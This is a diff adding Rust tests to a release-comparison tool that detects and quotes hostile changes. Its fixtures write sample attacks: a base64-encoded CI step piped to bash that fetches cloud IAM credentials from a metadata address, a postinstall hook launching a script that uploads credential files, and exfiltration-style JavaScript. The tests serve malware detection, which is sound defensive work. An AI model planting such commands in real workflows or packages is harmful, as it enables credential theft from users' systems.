@@ -761,6 +761,201 @@ fn a_script_hidden_in_a_binary_is_quoted_as_what_it_says() -> Result<()> {
     Ok(())
 }
 
+/// A workflow is poisoned in the script of one step, which is analyzed on its
+/// own and is nowhere but in the workflow.
+#[test]
+fn a_script_that_a_workflow_declares_is_quoted_from_the_workflow() -> Result<()> {
+    use base64::Engine as _;
+    let blob = base64::engine::general_purpose::STANDARD
+        .encode("id\ncurl http://192.0.2.1/meta-data/iam/security-credentials\n");
+    let (old, new) = (tempfile::tempdir()?, tempfile::tempdir()?);
+    let workflow = |run: &str| format!("jobs:\n  a:\n    steps:\n      - run: {run}\n");
+    std::fs::write(old.path().join("ci.yml"), workflow("make"))?;
+    let run = format!("echo \"{blob}\" | base64 -d | bash");
+    std::fs::write(new.path().join("ci.yml"), workflow(&run))?;
+    let (id, step) = ("objectives/a/b/c/theft::x", "ci.yml!!/jobs/a/steps/0/run");
+    let compared = compared(json!([
+        {"path":"ci.yml","file_type":"yaml","status":"changed","scopes":{}},
+        {"path":step,"file_type":"shell","status":"changed","scopes":{"traits":{"added":[found(id, "hostile")]}}}
+    ]));
+    let mut report = judged(&compared, CLEAN, CLEAN);
+    let mut analyzed = AnalysisReport::new(cleave::TargetInfo::default());
+    analyzed.findings.push(serde_json::from_value(json!({
+        "id":id, "kind":"indicator", "desc":id, "conf":0.9, "crit":"hostile",
+        "evidence":[
+            {"method":"text","value":"iam/security-credentials","location":"0x6"},
+            {"method":"raw","value":"base64 -d | bash","location":"0x60"}
+        ]
+    }))?);
+    report.matches = Matches::of(&analyzed, step, &[id].into());
+    let options = AnalysisOptions::default();
+    let side = |name, path| Side { name, path };
+    let change = Change::from_comparison(
+        side("a", old.path()),
+        side("b", new.path()),
+        &options,
+        compared,
+    );
+    let proof = change.proof(&report, 10)?;
+    let [shown] = proof.behaviors.as_slice() else {
+        panic!("{proof:?}");
+    };
+    assert!(shown.quotes.iter().all(|quote| quote.path == "ci.yml"));
+    let hidden: Vec<_> = (shown.quotes.iter())
+        .filter(|quote| quote.hidden == [Hidden::Base64])
+        .map(|quote| quote.text.as_str())
+        .collect();
+    assert_eq!(
+        hidden,
+        ["curl http://192.0.2.1/meta-data/iam/security-credentials"]
+    );
+    Ok(())
+}
+
+/// A rule about the release as a whole sums up what its files do, and is told
+/// last, unless nothing else is as bad: then it is why the release is hostile.
+#[test]
+fn the_claim_that_convicts_leads_with_its_lines() -> Result<()> {
+    let (old, new) = (tempfile::tempdir()?, tempfile::tempdir()?);
+    std::fs::write(old.path().join("a.js"), "keep();\n")?;
+    let text = "dns.resolveTxt(exfilDomain);\nspawnDetached(stolenArchive);\n";
+    std::fs::write(new.path().join("a.js"), text)?;
+    let (part, whole) = ("objectives/a/b/c/part::x", "objectives/a/b/c/whole::x");
+    let lead = |crit: &str| -> Result<String> {
+        let compared = compared(json!([{
+            "path":"a.js", "file_type":"javascript", "status":"changed",
+            "scopes":{"traits":{"added":[found(part, crit)]}},
+            "findings":[{
+                "id":whole, "kind":"indicator", "desc":whole, "conf":0.9, "crit":"hostile",
+                "trait_refs":[part]
+            }]
+        }]));
+        let mut report = judged(&compared, CLEAN, CLEAN);
+        let mut analyzed = AnalysisReport::new(cleave::TargetInfo::default());
+        let evidence = |value: &str| {
+            let at = text.find(value).unwrap_or_default();
+            json!({"method":"text","value":value,"location":format!("{at:#x}")})
+        };
+        analyzed.findings.push(serde_json::from_value(json!({
+            "id":part, "kind":"indicator", "desc":part, "conf":0.9, "crit":crit,
+            "evidence":[evidence("exfilDomain"), evidence("stolenArchive")]
+        }))?);
+        report.matches = Matches::of(&analyzed, "a.js", &[part].into());
+        let options = AnalysisOptions::default();
+        let side = |name, path| Side { name, path };
+        let change = Change::from_comparison(
+            side("a", old.path()),
+            side("b", new.path()),
+            &options,
+            compared,
+        );
+        let proof = change.proof(&report, 10)?;
+        let first = proof.behaviors.first();
+        assert!(
+            first.is_some_and(|shown| shown.quotes.len() == 2),
+            "{proof:?}"
+        );
+        Ok(first
+            .map(|shown| shown.found.id.clone())
+            .unwrap_or_default())
+    };
+    assert_eq!(lead("suspicious")?, whole);
+    assert_eq!(lead("hostile")?, part);
+    Ok(())
+}
+
+#[test]
+fn an_archive_in_a_release_is_listed_for_what_it_holds() -> Result<()> {
+    use std::io::Write as _;
+    let dir = tempfile::tempdir()?;
+    let pack = |name: &str, members: &[(&str, &str)]| -> Result<std::path::PathBuf> {
+        let path = dir.path().join(name);
+        let mut zip = zip::ZipWriter::new(std::fs::File::create(&path)?);
+        for (name, text) in members {
+            zip.start_file(*name, zip::write::SimpleFileOptions::default())?;
+            zip.write_all(text.as_bytes())?;
+        }
+        zip.finish()?;
+        Ok(path)
+    };
+    let old = pack("a.zip", &[("data.gz", "one"), ("b", "b")])?;
+    let new = pack(
+        "b.zip",
+        &[("data.gz", "another"), ("b", "b"), ("lib.jar", "jar")],
+    )?;
+    let compared = compared(json!([
+        {"path":"<root>!!data.gz","file_type":"gzip","status":"changed","scopes":{}},
+        {"path":"<root>!!data.gz!!data","file_type":"json","status":"changed","scopes":{}},
+        {"path":"<root>!!lib.jar","file_type":"jar","status":"added","scopes":{}},
+        {"path":"<root>!!lib.jar!!a.class","file_type":"class","status":"added","scopes":{}}
+    ]));
+    let options = AnalysisOptions::default();
+    let side = |name, path| Side { name, path };
+    let change = Change::from_comparison(side("a", &old), side("b", &new), &options, compared);
+    let files = change.files(&[], 10)?;
+    let paths: Vec<_> = files.iter().map(|file| file.path.as_str()).collect();
+    assert_eq!(paths, ["lib.jar", "data.gz"]);
+    Ok(())
+}
+
+/// What starts a payload is one line, and the payload has a hundred to show.
+#[test]
+fn every_hostile_file_has_a_place() -> Result<()> {
+    let (old, new) = (tempfile::tempdir()?, tempfile::tempdir()?);
+    let words = ["alpha", "bravo", "charlie", "delta", "echo", "foxtrot"];
+    let payload: String = (words.iter())
+        .map(|word| format!("upload(read('/secrets/{word}/credentials'));\n"))
+        .collect();
+    std::fs::write(old.path().join("run.json"), "{}\n")?;
+    let starter = "{\"postinstall\": \"node z.js\"}\n";
+    std::fs::write(new.path().join("run.json"), starter)?;
+    std::fs::write(new.path().join("z.js"), &payload)?;
+    let id = |word: &str| format!("objectives/a/b/{word}::x");
+    let start = id("start");
+    let ids: Vec<_> = words.iter().map(|word| id(word)).collect();
+    let all: Vec<_> = ids.iter().map(|id| found(id, "hostile")).collect();
+    let compared = compared(json!([
+        {"path":"run.json","file_type":"json","status":"changed","scopes":{"traits":{"added":[found(&start, "hostile")]}}},
+        {"path":"z.js","file_type":"javascript","status":"added","scopes":{"traits":{"added":all}}}
+    ]));
+    let mut report = judged(&compared, CLEAN, CLEAN);
+    let matched = |path: &str, text: &str, rules: &[(&str, &str)]| -> Result<Matches> {
+        let mut analyzed = AnalysisReport::new(cleave::TargetInfo::default());
+        for (id, value) in rules {
+            let at = text.find(value).unwrap_or_default();
+            analyzed.findings.push(serde_json::from_value(json!({
+                "id":id, "kind":"indicator", "desc":id, "conf":0.9, "crit":"hostile",
+                "evidence":[{"method":"raw","value":value,"location":format!("{at:#x}")}]
+            }))?);
+        }
+        let ids = rules.iter().map(|(id, _)| *id).collect();
+        Ok(Matches::of(&analyzed, path, &ids))
+    };
+    let values: Vec<_> = (words.iter())
+        .map(|word| format!("/secrets/{word}/credentials"))
+        .collect();
+    let rules: Vec<_> = (ids.iter().zip(&values))
+        .map(|(id, value)| (id.as_str(), value.as_str()))
+        .collect();
+    report.matches = matched("z.js", &payload, &rules)?;
+    (report.matches.rules).extend(matched("run.json", starter, &[(&start, "node z.js")])?.rules);
+    let options = AnalysisOptions::default();
+    let side = |name, path| Side { name, path };
+    let change = Change::from_comparison(
+        side("a", old.path()),
+        side("b", new.path()),
+        &options,
+        compared,
+    );
+    let proof = change.proof(&report, 4)?;
+    let shown: Vec<_> = (proof.behaviors.iter())
+        .map(|shown| shown.quotes[0].path.as_str())
+        .collect();
+    assert_eq!(shown, ["z.js", "z.js", "z.js", "run.json"]);
+    assert_eq!(proof.more.len(), 3);
+    Ok(())
+}
+
 /// An archive can name its version in the directory that holds everything, and
 /// then a diff leaves that out of every path.
 #[test]
